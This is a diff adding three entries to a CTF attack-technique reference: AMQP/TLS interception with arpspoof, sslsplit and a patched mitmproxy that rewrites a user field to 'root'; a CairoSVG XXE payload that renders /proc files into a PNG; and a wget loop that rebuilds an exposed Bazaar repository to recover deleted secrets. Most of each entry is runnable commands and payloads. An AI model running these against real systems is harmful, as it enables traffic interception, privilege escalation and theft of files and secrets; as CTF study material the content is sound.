@@ -9,6 +9,9 @@ CVE-era and 2018-era advanced server-side techniques (CSAW, 35C3, ASIS, PlaidCTF
 - [SoapClient _user_agent CRLF Method Smuggling (35C3 2018)](#soapclient-_user_agent-crlf-method-smuggling-35c3-2018)
 - [`gopher://` No-Host URL Scheme Bypass (35C3 2018)](#gopher-no-host-url-scheme-bypass-35c3-2018)
 - [SSRF Credential Leak via Attacker-Specified Outbound URL (ASIS Finals 2018)](#ssrf-credential-leak-via-attacker-specified-outbound-url-asis-finals-2018)
+- [AMQP/TLS Interception via sslsplit + arpspoof (TAMUctf 2019)](#amqptls-interception-via-sslsplit--arpspoof-tamuctf-2019)
+- [CairoSVG XXE via Oversized width= (BSidesSF 2019)](#cairosvg-xxe-via-oversized-width-bsidessf-2019)
+- [Bazaar (.bzr) Repository Reconstruction via bzr check Loop (STEM CTF 2019)](#bazaar-bzr-repository-reconstruction-via-bzr-check-loop-stem-ctf-2019)
 
 ---
 
@@ -123,3 +126,91 @@ Authorization: Basic YmlnYnJvdGhlcjo0UWozcmM0WmhOUUt2N1J6
 **Key insight:** Any SSRF where the client library uses per-request credentials (`requests.auth`, `urllib3 auth_header`, Python `http.client` default credentials) leaks them if the attacker picks the target URL. Strip `Authorization` on redirects and never attach credentials by default.
 
 **References:** ASIS CTF Finals 2018 — Gunshop 2, writeup 12420
+
+---
+
+## AMQP/TLS Interception via sslsplit + arpspoof (TAMUctf 2019)
+
+**Pattern:** A web shim posts a JSON job `{"user": "alice", "code": "..."}` to an internal RabbitMQ broker on `5671/tcp` (AMQPS). Clients almost never pin certificates, so ARP-spoofing both hosts onto the attacker and terminating TLS with sslsplit yields plaintext AMQP frames you can log and rewrite (swap `"alice"` for `"root"` mid-stream to escalate privileges).
+
+```bash
+# 1. Sit between the web server and the broker (both ways)
+arpspoof -i eth0 -t 172.30.0.2 172.30.0.4 &
+arpspoof -i eth0 -t 172.30.0.4 172.30.0.2 &
+
+# 2. Redirect the AMQP port into sslsplit
+sudo iptables -t nat -A PREROUTING -p tcp --destination-port 5671 -j REDIRECT --to-ports 1234
+openssl genrsa -out ca.key 4096
+openssl req -new -x509 -days 1826 -key ca.key -out ca.crt
+mkdir /tmp/sslsplit logdir
+sudo sslsplit -D -l connections.log -j /tmp/sslsplit -S logdir/ -k ca.key -c ca.crt ssl 0.0.0.0 1234
+cat logdir/*    # shows plaintext AMQP frames with the JSON body
+
+# 3. For on-the-fly rewriting, patch mitmproxy's raw TCP layer:
+#    mitmproxy/proxy/protocol/rawtcp.py, RawTCPLayer._handle_server_message():
+#        x = buf[:size].tobytes().replace(b'"user": "alice",', b'"user": "root", ')
+#        tcp_message = tcp.TCPMessage(dst == server, x)
+mitmproxy --mode transparent --listen-port 1234 --ssl-insecure \
+          --tcp-hosts 172.30.0.2 --tcp-hosts 172.30.0.4
+```
+
+**Key insight:** Clients without certificate pinning accept any CA-signed cert; sslsplit terminates TLS and forwards plaintext to its log, so any TLS-wrapped protocol (AMQP, IRC, MQTT, LDAPS, custom binary) becomes observable and — with a trivial mitmproxy patch — modifiable. Burp and mitmproxy focus on HTTPS; for arbitrary protocols, reach for sslsplit/sslsniff plus a pinhole in the TCP layer.
+
+**References:** TAMUctf 2019 — Homework Help, writeup 13477
+
+---
+
+## CairoSVG XXE via Oversized width= (BSidesSF 2019)
+
+**Pattern:** A web service renders user-supplied SVG to PNG with CairoSVG. CairoSVG (and librsvg/ImageMagick/rsvg-convert) resolves XML `DOCTYPE` entities before rasterising, so an XXE entity referenced inside `<text>` is drawn into the PNG. The gotcha: the rendered pixels have to fit the string — for a large file such as `/proc/self/status`, bump `width` up to ~20000 (max ~34000 before the server times out during rasterisation) so the text does not get clipped.
+
+```xml
+<?xml version="1.0" standalone="no"?>
+<!DOCTYPE svg [<!ENTITY xx SYSTEM "file:///proc/self/status">]>
+<svg height="300" width="20000" xmlns="http://www.w3.org/2000/svg">
+  <text x="0" y="15" fill="red">test &xx;; test</text>
+</svg>
+```
+
+Upload, download the PNG, and read the flag off the image (eyeball or OCR). When hunting the flag path, dump `/proc/self/status` first to find the PID, then probe `/proc/<pid>/cwd/flag.txt`, `/proc/<pid>/cmdline`, and `/proc/<pid>/environ`. If the first pass clips (e.g. width=3000), re-render wider — BSidesSF 2019 SVGMagic landed the flag only at `width="3000"` because the target path was short.
+
+**Key insight:** SVG renderers that honour DOCTYPE + ENTITY expansion are XXE-vulnerable just like any XML parser; enlarge `width` to fit large file contents into the rendered image, and remember the output channel is *pixels*, not text — `grep` the PNG for the flag after OCR (e.g. `tesseract img.png -`) or open it manually.
+
+**References:** BSidesSF 2019 CTF — SVGMagic (PNGSVG), writeup 13711. See also the svglib variant in [server-side.md](server-side.md).
+
+---
+
+## Bazaar (.bzr) Repository Reconstruction via bzr check Loop (STEM CTF 2019)
+
+**Pattern:** Web server exposes `/.bzr/` (HTTP 403 on the index, 200 on files). Bazaar stores history as a handful of index + pack files; `bzr check` tolerates partial repos and, on missing data, names the expected path in its error message. A loop that reads each error and `wget`s the corresponding file rebuilds the repository, after which `bzr revert` and `bzr diff` expose every committed revision — including secrets that were later removed.
+
+```bash
+# 1. Seed a local repo so bzr has a skeleton to work with
+mkdir ctf && cd ctf && bzr init
+echo foo > foo.txt && bzr add && bzr commit -m init && rm foo.txt
+
+# 2. Replace the pointer files with copies from the victim
+cd .bzr/branch     && rm last-revision && wget http://target/.bzr/branch/last-revision
+cd ../checkout     && rm dirstate       && wget http://target/.bzr/checkout/dirstate
+cd ../repository   && rm pack-names     && wget http://target/.bzr/repository/pack-names
+cd ../../
+
+# 3. Loop until bzr check stops complaining about missing indices/packs
+while true; do
+  OUT=$(bzr check 2>&1)
+  [[ "$OUT" != *"No such file:"* ]] && break
+  F=$(echo "$OUT" | sed 's/.*\([0-9a-f]\{32\}\).*/\1/')
+  for EXT in cix iix rix six tix; do
+    wget -P .bzr/repository/indices/ "http://target/.bzr/repository/indices/$F.$EXT"
+  done
+  wget -P .bzr/repository/packs/ "http://target/.bzr/repository/packs/$F.pack"
+done
+bzr revert
+
+# 4. Mine every revision for interesting diffs
+for R in $(bzr log --line | awk '{print $1}'); do bzr diff -r$((R-1))..$R; done
+```
+
+**Key insight:** Exposed `.bzr/` (or `.git/`, `.hg/`, `.svn/`) directories leak full commit history; bzr is particularly friendly because it tolerates partial repos and reports the missing path verbatim, so a wget-in-a-loop solver finishes the job. Always diff revisions, not just `HEAD` — flags, wallet keys, and decryption keys are often *removed* in a later commit but still recoverable. Once the tree is reconstructed you can chain with challenges like STEM CTF "Medium is overrated", where revision N stores a base64 ciphertext and revision M stores the AES-ECB key.
+
+**References:** STEM CTF Cyber Challenge 2019 — My First Blog & Medium is overrated, writeups 13380 and 13379
